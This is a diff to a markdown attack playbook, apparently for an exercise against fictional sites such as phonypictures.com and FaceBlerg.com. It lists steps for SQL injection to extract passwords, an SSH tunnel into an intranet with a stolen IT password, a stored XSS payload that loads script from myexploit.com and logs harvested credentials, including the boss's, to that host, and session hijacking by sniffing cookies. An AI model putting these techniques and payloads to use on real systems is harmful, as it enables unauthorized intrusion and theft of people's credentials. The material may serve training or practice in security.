@@ -7,8 +7,15 @@ Amazone.com website. Need to extract username and password for the IT guy. Very 
 SELECT * FROM products WHERE name LIKE "blah";
 ```
 
+## SSH Tunnel into the private intranet
+Use the IT guy's password to do an SSL tunnel into the company intranet. 
+
+```
+ssh -f itguy@phonypictures.com -L 8000:intranet.phonypictures.com:80 -N
+```
+
 ## XSS (Persistent)
-Company intranet has a forum page. Posting new items to the page does not strip html / js tags. Can insert:
+Get the bosses's password from Intranet site. The Company Intranet site has a forum page. Posting new items to the page does not strip html / js tags. Can insert:
 
 ```
 <script type="text/javascript" src="http://myexploit.com/exploit.js"></script>
@@ -28,6 +35,8 @@ $("#submit").click(function() {
    });
 });
 ```
+
+Can have all of the login attempts logged at http://myexploit.com/credentials and can automatically add the credentials of other people logging in (e.g. the Boss) once the first post is successful. 
 
 ## Packet Sniffing & Session HiJacking
 Watch passing traffic (on something like wireshark). Find a session cookie for FaceBlerg.com. Use a proxy (like burp proxy) or POSTMan (Chrome) to inject this cookie into our session. 
